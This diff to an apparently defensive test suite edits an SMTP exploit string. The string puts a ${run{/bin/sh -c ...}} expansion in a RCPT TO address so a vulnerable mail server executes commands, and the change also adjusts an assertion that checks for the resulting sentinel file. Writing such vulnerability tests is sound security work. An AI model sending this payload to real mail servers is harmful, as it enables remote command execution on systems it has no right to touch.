@@ -349,7 +349,7 @@ P7_PROBE_SMTP = (b"EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\n"
 # argument split (transport_set_up_command dequotes "..." arguments).
 P7_EXPLOIT_SMTP = (b"MAIL FROM:<a@b>\r\n"
                    rb"RCPT TO:<${run{\x2Fbin\x2Fsh\x20-c\x20\x22id"
-                   rb"\x3E\x2Fscratch\x2Frce-sentinel\x22}}>" + b"\r\n"
+                   rb"\x3E\x2Fscratch\x2Frce-sentinel\x22}}@b>" + b"\r\n"
                    b"DATA\r\n\r\n.\r\nQUIT\r\n")
 P7_COND = (b"""primary_hostname = sovereign.p7
 domainlist local_domains = @ : localhost
@@ -465,7 +465,7 @@ class P7VulnerableTests(P7Base):
             sentinel = self.sentinel(instance)
             self.assertTrue(sentinel.startswith(b"uid="),
                             "the pipe recipient never delivered: "
-                            f"status {status!r} reply {reply[:200]!r}")
+                            f"status {status!r} reply {reply!r}")
             evidence.append(dict(principal=instance[1].principal,
                                  status=status.decode(),
                                  sentinel_uid=sentinel.decode()[:16]))
